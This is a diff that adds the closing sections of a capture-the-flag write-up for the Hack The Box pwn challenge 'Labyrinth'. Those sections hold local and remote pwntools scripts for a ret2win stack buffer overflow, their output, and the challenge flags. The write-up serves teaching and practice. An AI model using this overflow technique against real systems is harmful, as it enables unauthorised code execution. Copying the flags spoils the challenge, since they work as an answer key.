@@ -400,4 +400,198 @@ Parameters:
 
 
 
+### 8.2 Local Exploit Script
+
+```
+import struct
+import subprocess
+
+target = 0x401256
+
+payload = b"A" * 56 + struct.pack("<Q", target)
+
+data = b"69\n" + payload + b"\n"
+
+p = subprocess.run(
+    ["./labyrinth"],
+    input=data,
+    stdout=subprocess.PIPE,
+    stderr=subprocess.STDOUT,
+    timeout=5
+)
+
+print(p.stdout.decode("latin-1", errors="replace"))
+print("\nReturn code:", p.returncode)
+```
+
+### 8.3 Local Exploitation Result
+
+The exploit successfully executed `escape_plan()`.
+
+Local testing flag:
+
+```
+HTB{f4k3_fl4g_4_t35t1ng}
+```
+
+> [!warning] Important  
+> This was the local testing flag included in the scenario files. It was not the actual remote challenge flag.
+
+The return code was:
+
+```
+-11
+```
+
+This occurred because the function eventually returned through an invalid return address. However, the flag had already been printed.
+
+## 9. Remote Docker Exploitation
+
+After confirming the local exploit, spawn the challenge Docker instance.
+
+**Remote Target:**
+
+```
+IP Address: 154.57.164.78
+Port: 31081
+```
+
+### 9.1 Remote Exploit Script
+
+Install pwntools if required:
+
+```
+pip install pwntools
+```
+
+Execute the remote exploit:
+
+```
+from pwn import *
+
+context.arch = "amd64"
+context.log_level = "info"
+
+HOST = "154.57.164.78"
+PORT = 31081
+
+OFFSET = 56
+WIN = 0x401256
+
+io = remote(HOST, PORT)
+
+# Select the correct door
+io.recvuntil(b">> ")
+io.sendline(b"69")
+
+# Construct the buffer overflow payload
+payload = b"A" * OFFSET + p64(WIN)
+
+# Send the exploit
+io.recvuntil(b">> ")
+io.sendline(payload)
+
+# Receive the remote output
+result = io.recvall(timeout=5)
+
+print(result.decode("latin-1", errors="replace"))
+
+io.close()
+```
+
+### 9.2 Remote Exploitation Output
+
+```
+[+] Opening connection to 154.57.164.78 on port 31081: Done
+
+[-] YOU FAILED TO ESCAPE!
+
+                \O/
+                 |
+                / \
+
+Congratulations on escaping! Here is a sacred spell to help you continue your journey:
+
+HTB{3sc4p3_fr0m_4b0v3}
+```
+
+The remote exploit successfully redirected execution to `escape_plan()` and retrieved the actual challenge flag.
+
+## 10. Completed Attack Chain
+
+```
+1. Reconnaissance
+      |
+      v
+2. Binary Identification
+      |
+      v
+3. Security Protections Analysis
+      |
+      v
+4. Main Function Disassembly
+      |
+      v
+5. Door Validation
+      |
+      v
+6. Buffer Overflow Identification
+      |
+      v
+7. Return Address Offset Calculation
+      |
+      v
+8. escape_plan() Function Identification
+      |
+      v
+9. Ret2Win Payload Construction
+      |
+      v
+10. Local Exploitation
+      |
+      v
+11. Remote Docker Exploitation
+      |
+      v
+12. Flag Retrieved Successfully
+```
+
+## 11. Final Flag
+
+> [!success] Challenge Completed
+
+```
+HTB{3sc4p3_fr0m_4b0v3}
+```
+
+## 12. Key Takeaways
+
+- Identifying binary protections using `checksec`.
+    
+- Reading ELF symbols using `nm`.
+    
+- Analyzing assembly with `objdump`.
+    
+- Identifying an oversized `fgets()` input.
+    
+- Calculating stack buffer overflow offsets.
+    
+- Understanding saved RBP and return address overwrites.
+    
+- Redirecting execution to an existing function using Ret2Win.
+    
+- Testing an exploit locally before attacking a remote Docker instance.
+    
+- Using pwntools to automate remote exploitation.
+    
+
+---
+
+**Challenge:** Labyrinth  
+**Category:** Pwn  
+**Difficulty:** Easy  
+**Result:** Successfully Solved  
+**Points:** 975
+
+
 
